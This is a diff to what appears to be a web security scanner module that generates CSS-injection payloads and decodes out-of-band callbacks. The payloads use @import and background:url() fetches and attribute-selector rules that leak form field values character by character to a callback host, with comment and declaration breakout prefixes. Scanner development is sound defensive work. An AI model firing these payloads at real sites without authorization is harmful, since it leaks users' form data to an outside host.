@@ -7,10 +7,11 @@ request, which is recorded as CALLBACK_OBSERVED (tier A), never CONFIRMED.
 Two payload shapes are generated at scan time because they carry a per-scan
 canary:
 
-  Shape A  direct fetch:  ;background:url("<canary>/<leak>")
-                          @import url("<canary>/<leak>");
-  Shape B  attribute-selector exfil, leaks values of adjacent elements:
-                          input[value^="a"]{background:url("<canary>/a")}
+  import   @import url("<base>/<token>/<leak>")   -- gated by style-src
+  fetch    background:url("<base>/<token>/<leak>") -- gated by img-src
+  selector <input[name=x][value^="a"]{background:url(...)} -- img-src, and
+           leaks values of adjacent elements without fetching from the CSS
+           sink itself.
 
 When no OOB provider is configured the payloads still fire against an inert
 .invalid host and the finding is graded honestly as a candidate with an
@@ -27,6 +28,24 @@ CSS_TOKEN_PREFIX = "c"
 # --css-exfil-chars so a single stylesheet stays small.
 SELECTOR_ALPHABET = "abcdefghijklmnopqrstuvwxyz0123456789"
 INERT_HOST = "https://css-exfil.invalid"
+
+
+class CssVector:
+    """One generated payload plus the metadata needed to decode its hits."""
+
+    def __init__(self, shape, name, payload, base="", token="", charset="",
+                 target=None, kind=""):
+        self.shape = shape
+        self.name = name
+        self.payload = payload
+        self.base = base
+        self.token = token
+        self.charset = charset
+        self.target = target or {}
+        self.kind = kind
+
+    def __repr__(self):
+        return "CssVector(%s:%s)" % (self.shape, self.name)
 
 
 def surface(ctx):
@@ -63,110 +82,224 @@ def has_provider(state):
 
 
 def _leak_url(base, token, char):
-    return "%s/%s" % (base.rstrip("/"), char)
+    base = base.rstrip("/")
+    if token and not base.endswith(token):
+        base = "%s/%s" % (base, token)
+    return "%s/%s" % (base, char)
+
+
+def breakout_for(kind, ctx=None):
+    """Prefixes that re-open a valid CSS context before injecting a rule."""
+    ctx = ctx or {}
+    if kind == "block":
+        if ctx.get("in_comment"):
+            return ["*/"]
+        return [""]
+    if kind == "inline":
+        if ctx.get("in_value"):
+            return [";"]
+        return [""]
+    return [""]
+
+
+def fetch_vectors(kind, base, token):
+    """Shape import and shape fetch vectors for a block/inline reflection."""
+    probe = _leak_url(base, token, "x")
+    # A leading ';' terminates any existing declaration in a style attribute
+    # and is ignored when the attribute is empty, so it is safe for both.
+    prefix = ";" if kind == "inline" else breakout_for(kind, {})[0]
+    if kind == "inline":
+        return [
+            CssVector("import", "import", '%s@import url("%s");' % (prefix, probe),
+                      base, token, kind=kind),
+            CssVector("fetch", "fetch-bg", '%sbackground:url("%s")' % (prefix, probe),
+                      base, token, kind=kind),
+        ]
+    return [
+        CssVector("import", "import", '%s@import url("%s");' % (prefix, probe),
+                  base, token, kind=kind),
+        CssVector("fetch", "fetch-bg", '%sbody{background:url("%s")}' % (prefix, probe),
+                  base, token, kind=kind),
+    ]
+
+
+def selector_vector(target, base, token, charset="abcdefgh", kind="block"):
+    """Build one attribute-selector stylesheet for a leak target."""
+    charset = "".join(dict.fromkeys(charset or SELECTOR_ALPHABET))
+    tag = str(target.get("tag") or "").lower()
+    name = str(target.get("name") or "")
+    ident = str(target.get("id") or "")
+    attr = str(target.get("attr") or "value")
+    if name:
+        target_sel = '%s[name="%s"]' % (tag or "*", name)
+    elif ident:
+        target_sel = "%s#%s" % (tag or "*", ident)
+    else:
+        target_sel = tag or "*"
+    rules = []
+    for ch in charset:
+        rules.append('%s[%s^="%s"]{background:url("%s")}'
+                     % (target_sel, attr, ch, _leak_url(base, token, ch)))
+    prefix = breakout_for(kind, {})[0]
+    return CssVector("selector", "selector", prefix + "".join(rules),
+                     base, token, charset, target, kind)
+
+
+def selector_vectors(target, base, token, chars=8, kind="block"):
+    """Split the selector payload across --css-exfil-chars chunks."""
+    chars = max(1, int(chars or 8))
+    return [selector_vector(target, base, token,
+                            SELECTOR_ALPHABET[:chars], kind)]
 
 
 def payloads(surface_name, base, token, chars=8, selector_target=""):
-    """Build (name, payload) pairs for one injection surface.
-
-    `base` already contains the per-scan token; a trailing /<leak> is appended
-    so the collaborator/interactsh hit decodes the leaked character.
-    """
-    out = []
-    probe = _leak_url(base, token, "x")
-    if surface_name == "css_block":
-        out.append(("css:@import", '@import url("%s");' % probe))
-        out.append(("css:bg", "body{background:url(\"%s\")}" % probe))
-        if selector_target:
-            out.append(("css:selector",
-                        _selector_sheet(base, token, selector_target, chars)))
-    else:  # css_inline (style="" attribute reflection)
-        out.append(("css:bg-inline", ';background:url("%s")' % probe))
-        out.append(("css:import-inline", ';@import url("%s");' % probe))
-        if selector_target:
-            # Inline reflection cannot host a rule by itself; attempt to close
-            # the attribute and open a style block (harmless if it fails).
-            out.append(("css:selector-inline",
-                        '"></style><style>%s</style><x a="'
-                        % _selector_sheet(base, token, selector_target, chars)))
+    """Build (name, payload) pairs for one injection surface (compat helper)."""
+    kind = "inline" if str(surface_name).endswith("inline") else "block"
+    out = [("css:" + v.name, v.payload)
+           for v in fetch_vectors(kind, base, token)]
+    if selector_target:
+        target = {"tag": "input", "name": selector_target, "attr": "value"}
+        out.append(("css:selector", selector_vector(
+            target, base, token, SELECTOR_ALPHABET[:max(1, int(chars or 8))],
+            kind).payload))
     return out
 
 
-def _selector_sheet(base, token, target, chars):
-    chars = max(1, int(chars or 8))
-    rules = []
-    for ch in SELECTOR_ALPHABET[:chars]:
-        rules.append('%s[value^="%s"]{background:url("%s")}'
-                     % (target, ch, _leak_url(base, token, ch)))
-    return "".join(rules)
+def _own_blob(hit, token):
+    return " ".join(str(hit.get(k) or "") for k in
+                    ("path", "url", "full-id", "unique-id"))
 
 
-def decode_chars(hits, token):
-    """Extract leaked characters from collaborator/interactsh hits."""
+def _own_chars(vector, hits):
     out = []
+    charset = vector.charset or ""
     for hit in hits or []:
         if not isinstance(hit, dict):
             continue
-        blob = " ".join(str(hit.get(k) or "") for k in
-                        ("path", "url", "full-id", "unique-id"))
-        seg = ""
-        if token and token in blob:
-            seg = blob.split(token, 1)[1]
-        if not seg:
-            seg = blob.rstrip("/").rsplit("/", 1)[-1]
-        seg = seg.strip("/ .")
-        if seg and len(seg) <= 8 and seg not in out:
-            out.append(seg)
+        blob = _own_blob(hit, vector.token)
+        if vector.token and vector.token not in blob:
+            continue
+        seg = blob.split(vector.token, 1)[1] if vector.token in blob else blob
+        for ch in seg:
+            if ch.isalnum() and (not charset or ch in charset) and ch not in out:
+                out.append(ch)
     return "".join(out)
 
 
+def leaked(vector, hits):
+    """Characters decoded from hits that belong to this vector's own token."""
+    return _own_chars(vector, hits)
+
+
+def is_hit(vector, hits):
+    """True when any hit contains this vector's token."""
+    if not vector.token:
+        return False
+    return any(isinstance(h, dict) and vector.token in _own_blob(h, vector.token)
+               for h in hits or [])
+
+
+def decode_chars(hits, token):
+    vector = CssVector("", "", "", token=token)
+    return _own_chars(vector, hits)
+
+
+def evidence(vector, hits):
+    own = [h for h in hits or [] if isinstance(h, dict)
+           and vector.token and vector.token in _own_blob(h, vector.token)]
+    return {
+        "type": "css_exfil",
+        "detection_method": "css-exfil",
+        "provider": getattr(vector, "provider", "") or "oob",
+        "token": vector.token,
+        "chars": leaked(vector, hits),
+        "shape": vector.shape,
+        "target": dict(vector.target or {}),
+        "hit_count": len(own),
+        "hits": own[:20],
+        "verification": "CALLBACK_OBSERVED",
+        "note": "CSS exfil proves a fetched stylesheet, never browser-confirmed "
+                "script execution",
+    }
+
+
 def deliver(point, opts, state, result, ctx, csp_info=None, send_fn=None,
-            limiter=None, factory=None):
+            limiter=None, factory=None, browser=None):
     """Fire CSS exfil payloads for one reflected css injection point."""
     surface_name = surface(ctx)
     if not surface_name:
         return None
+    kind = "block" if surface_name == "css_block" else "inline"
     feasible = xf_csp.css_exfil_feasible(csp_info or state.get("csp") or {})
-    provider = _acquire(state)
-    token, base, provider_name = provider
+    token, base, provider_name = _acquire(state)
     if not token:
         token = CSS_TOKEN_PREFIX + secrets.token_hex(6)
         base = "%s/%s" % (INERT_HOST, token)
         provider_name = "none"
 
     chars = max(1, int(getattr(opts, "css_exfil_chars", 8) or 8))
-    target = str(getattr(opts, "css_selector_target", "") or "")
-    gen = payloads(surface_name, base, token, chars, target)
+    target_name = str(getattr(opts, "css_selector_target", "") or "")
+
+    vectors = fetch_vectors(kind, base, token)
+    if target_name:
+        target = {"tag": target_name, "name": "", "id": "", "attr": "value"}
+        # A bare tag selector is valid; try a name selector only when the
+        # operator passed something that looks like a field name.
+        if not target_name.endswith(("input", "textarea", "select", "form")):
+            target = {"tag": "input", "name": target_name, "id": "",
+                      "attr": "value"}
+        vectors.extend(selector_vectors(target, base, token, chars, kind))
+
+    def shape_ok(vector):
+        if vector.shape == "import":
+            return feasible.get("shape_import", feasible.get("shape_a", True))
+        if vector.shape == "fetch":
+            return feasible.get("shape_fetch", True)
+        return feasible.get("shape_b", True)
+
+    vectors = [v for v in vectors if shape_ok(v)]
 
     sent = []
     if send_fn is not None:
-        for name, payload in gen:
-            if not feasible.get("shape_a"):
-                if name.startswith("css:@import") or name in (
-                        "css:bg", "css:bg-inline", "css:import-inline"):
-                    continue
-            if not feasible.get("shape_b") and "selector" in name:
-                continue
+        for vector in vectors:
             try:
-                resp = send_fn(factory, limiter, point, payload, opts,
+                resp = send_fn(factory, limiter, point, vector.payload, opts,
                                count_block=False)
             except Exception:
                 continue
             if not isinstance(resp, Exception):
-                sent.append(name)
+                sent.append(vector)
+
+    # A CSS url() only fires when a renderer parses the stylesheet. When the
+    # browser oracle is available, load the injected page once so reflected
+    # CSS can produce its callback without waiting for a victim.
+    if browser is not None and sent and provider_name != "none" \
+            and feasible.get("feasible"):
+        try:
+            if getattr(browser, "available", False):
+                render = next((v for v in sent if v.shape == "selector"), sent[0])
+                browser.verify(point, render.payload, token, "",
+                               reuse_token=True)
+        except Exception:
+            pass
 
     info = {
         "surface": surface_name,
+        "kind": kind,
         "provider": provider_name,
         "token": token if provider_name != "none" else "",
         "chars": chars,
-        "selector_target": target,
+        "selector_target": target_name,
         "feasible": feasible,
         "vectors_sent": len(sent),
-        "sent": sent,
+        "sent": [v.name for v in sent],
         "hits": [],
         "chars_leaked": "",
         "callback_confirmed": False,
+        "vectors": [
+            {"shape": v.shape, "name": v.name, "payload": v.payload,
+             "charset": v.charset, "target": v.target}
+            for v in sent],
     }
     result["css_exfil"] = info
 
@@ -179,9 +312,10 @@ def deliver(point, opts, state, result, ctx, csp_info=None, send_fn=None,
         "status": "CANDIDATE",
         "context": "css",
         "confidence": 55 if feasible.get("feasible") else 30,
-        "detail": "CSS injection at %s (shape A=%s, shape B=%s); %s" % (
-            surface_name, bool(feasible.get("shape_a")),
-            bool(feasible.get("shape_b")), reason),
+        "detail": "CSS injection at %s (import=%s, fetch=%s, selector=%s); %s" % (
+            surface_name, bool(feasible.get("shape_import")),
+            bool(feasible.get("shape_fetch")), bool(feasible.get("shape_b")),
+            reason),
         "css_exfil": True,
         "verification_reason": (
             "CSS injection candidate: %s" % (reason or "exfil not observed")),
@@ -200,7 +334,8 @@ def absorb(result, hits):
     info = result.get("css_exfil") or {}
     if not info or not hits:
         return False
-    chars = decode_chars(hits, info.get("token") or "")
+    token = info.get("token") or ""
+    chars = decode_chars(hits, token)
     info["hits"] = list(hits)
     info["chars_leaked"] = chars
     info["callback_confirmed"] = True
@@ -214,7 +349,7 @@ def absorb(result, hits):
                 info.get("provider") or "oob", chars or "(none)"))
         cand.setdefault("callback_evidence", {
             "type": "css-exfil", "provider": info.get("provider"),
-            "token": info.get("token"), "chars": chars,
+            "token": token, "chars": chars,
             "hit_count": len(hits),
         })
     return True
